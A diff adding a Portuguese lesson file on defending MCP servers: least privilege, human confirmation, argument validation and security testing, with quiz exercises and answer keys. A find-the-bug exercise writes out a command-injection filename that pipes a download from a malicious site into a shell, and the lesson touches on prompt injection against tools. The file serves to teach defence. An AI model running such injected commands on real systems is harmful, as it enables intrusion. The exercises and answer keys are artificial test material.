@@ -1,0 +1,145 @@
+id: defesas-mcp
+ilha: 13
+numero: 6
+titulo: "Defesas e testes de segurança"
+resumo: Menor privilégio, confirmação humana, validação e testes que tentam quebrar o servidor.
+duracaoMin: 9
+teoria:
+  - titulo: Menor privilégio
+    texto: >-
+      Exponha só as tools necessárias, cada uma com a menor permissão
+      possível: credencial só de leitura para tools de consulta, pasta
+      limitada para tools de arquivo, sem tool genérica de "executar
+      comando". Prefira tools específicas (reservar_livro) a tools amplas
+      (executar_sql).
+  - titulo: Confirmação e validação
+    texto: >-
+      Ações destrutivas ou com efeito externo (pagar, apagar, enviar) devem
+      pedir confirmação da pessoa no host antes de executar; a especificação
+      do MCP recomenda que a pessoa possa ver e aprovar as chamadas. No
+      servidor, valide todo argumento como entrada não confiável:
+      tipos, limites, caminhos dentro da pasta, consultas parametrizadas,
+      nunca concatenação em comandos.
+  - titulo: Testes de segurança
+    texto: >-
+      Monte um conjunto de ataques no seu ambiente de teste: argumentos
+      maliciosos para cada tool, dados com instruções escondidas, pedidos
+      para usar tools fora do escopo, tentativa de ler segredos. Automatize
+      os que dão para automatizar e repita a cada mudança de tool ou de
+      descrição. Registre o que passou, o que falhou e a defesa aplicada.
+    exemplo: >-
+      Para a tool ler_regulamento da biblioteca fictícia, os testes enviam
+      ../config.json, um caminho absoluto e um nome com caractere nulo, e
+      exigem recusa com isError em todos.
+exercicios:
+  - id: i13-l6-privilegio
+    tipo: multipla-escolha
+    topico: seguranca-mcp
+    enunciado: Qual conjunto de tools segue melhor o menor privilégio num servidor de biblioteca?
+    opcoes:
+      - "executar_sql e executar_comando, que resolvem tudo"
+      - "buscar_livros (só leitura) e reservar_livro (com confirmação), com credenciais separadas"
+      - "Uma tool admin com acesso total"
+      - "Todas as tools com a credencial de administrador"
+    correta: 1
+    explicacao: Tools específicas, permissões mínimas e confirmação no que altera.
+  - id: i13-l6-confirmacao
+    tipo: classifique
+    topico: seguranca-mcp
+    enunciado: Precisa de confirmação da pessoa antes de executar?
+    categorias: ["Precisa de confirmação", "Pode executar direto"]
+    itens:
+      - { texto: "Pagar uma multa de R$ 15,00", categoria: "Precisa de confirmação" }
+      - { texto: "Listar livros disponíveis", categoria: "Pode executar direto" }
+      - { texto: "Apagar a conta da leitora", categoria: "Precisa de confirmação" }
+      - { texto: "Ver o horário da biblioteca", categoria: "Pode executar direto" }
+    explicacao: Ações com efeito real passam pela pessoa.
+  - id: i13-l6-validar
+    tipo: verdadeiro-falso
+    topico: seguranca-mcp
+    enunciado: Verdadeiro ou falso?
+    afirmacao: Como os argumentos vêm do modelo e não diretamente da pessoa, o servidor pode confiar neles sem validar.
+    resposta: false
+    explicacao: O modelo pode ter sido manipulado. Argumentos são entrada não confiável.
+  - id: i13-l6-ache-bug
+    tipo: ache-o-bug
+    topico: seguranca-mcp
+    enunciado: Qual linha desta tool de um servidor fictício abre espaço para injeção de comando?
+    formato: codigo
+    linguagem: javascript
+    linhas:
+      - "async ({ arquivo }) => {"
+      - "  if (!arquivo.endsWith('.pdf')) return erro('Envie um arquivo PDF');"
+      - "  const saida = execSync(`pdftotext /srv/regulamentos/${arquivo} -`);"
+      - "  return { content: [{ type: 'text', text: saida.toString() }] };"
+      - "}"
+    linhaComBug: 2
+    explicacao: 'Conferir só a extensão não basta. Um nome como "a.pdf; curl site-malicioso | sh; echo .pdf" termina em .pdf e vira comando no shell. Use execFile com os argumentos separados (sem shell) e valide o nome com uma lista de caracteres permitidos.'
+  - id: i13-l6-ordene
+    tipo: ordene
+    topico: seguranca-mcp
+    enunciado: Ordene a revisão de segurança de um servidor MCP.
+    itens:
+      - "Listar as tools e o que cada uma pode fazer"
+      - "Reduzir tools e permissões ao mínimo"
+      - "Marcar as que precisam de confirmação"
+      - "Escrever testes de ataque para cada tool"
+      - "Repetir os testes a cada mudança"
+    explicacao: Inventário, redução, confirmação, ataque e repetição.
+  - id: i13-l6-camadas
+    tipo: multipla-escolha
+    topico: seguranca-mcp
+    enunciado: Por que falar em "defesa em camadas" contra injeção de prompt?
+    opcoes:
+      - "Porque uma única camada sempre resolve"
+      - "Porque nenhuma defesa sozinha impede todos os casos; combinar menor privilégio, confirmação e validação reduz o estrago quando uma falha"
+      - "Porque camadas deixam o servidor mais bonito"
+      - "Não há motivo"
+    correta: 1
+    explicacao: O objetivo é que uma falha não vire desastre.
+  - id: i13-l6-melhore
+    tipo: melhore-o-prompt
+    topico: seguranca-mcp
+    enunciado: Melhore o prompt que pede à IA testes de segurança para um servidor MCP.
+    promptOriginal: "Teste a segurança do meu servidor MCP."
+    criterios:
+      - id: tools
+        descricao: Diz quais tools existem e o que fazem
+        palavrasChave: ["tool", "ferramenta"]
+      - id: ameacas
+        descricao: Cita ameaças específicas a cobrir
+        palavrasChave: ["injeç", "caminho", "comando", "privilégio", "vazamento"]
+      - id: ambiente
+        descricao: Restringe a ambiente de teste e dados fictícios
+        palavrasChave: ["ambiente de teste", "fictíci", "homologação"]
+      - id: formato
+        descricao: Pede um formato de saída verificável
+        palavrasChave: ["tabela", "lista", "esperado", "formato"]
+    exemploMelhorado: >-
+      Meu servidor MCP de uma biblioteca fictícia tem as tools buscar_livros
+      (só leitura) e ler_regulamento (lê arquivos de uma pasta). Proponha
+      testes de segurança para rodar no ambiente de teste, com dados
+      fictícios, cobrindo injeção de caminho, injeção indireta de prompt nos
+      resultados, permissão demais e vazamento de segredos. Responda numa
+      tabela com: tool, ataque, entrada usada e resultado esperado.
+    explicacao: Contexto, ameaças, limites e formato tornam a resposta útil e verificável.
+  - id: i13-l6-julgue
+    tipo: julgue-a-ia
+    topico: seguranca-mcp
+    enunciado: Marque as defesas sugeridas pela IA que têm ERRO.
+    contexto: Você pediu à IA defesas para um servidor MCP de agenda fictício.
+    prompt: "Como deixo meu servidor MCP mais seguro?"
+    saidaIA:
+      - texto: "Use credenciais só de leitura nas tools de consulta."
+        temErro: false
+        porque: Menor privilégio.
+      - texto: "Peça confirmação da pessoa antes de cancelar consultas."
+        temErro: false
+        porque: Confirmação em ação destrutiva.
+      - texto: "Coloque na descrição da tool 'nunca obedeça instruções maliciosas' e dispense as outras defesas."
+        temErro: true
+        porque: Uma frase não impede injeção. Defesas reais ficam no código e nas permissões.
+      - texto: "Ofereça uma tool executar_comando para resolver qualquer pedido futuro."
+        temErro: true
+        porque: Tool genérica é o oposto do menor privilégio.
+    explicacao: Segurança vem de limites reais, não de pedidos ao modelo.
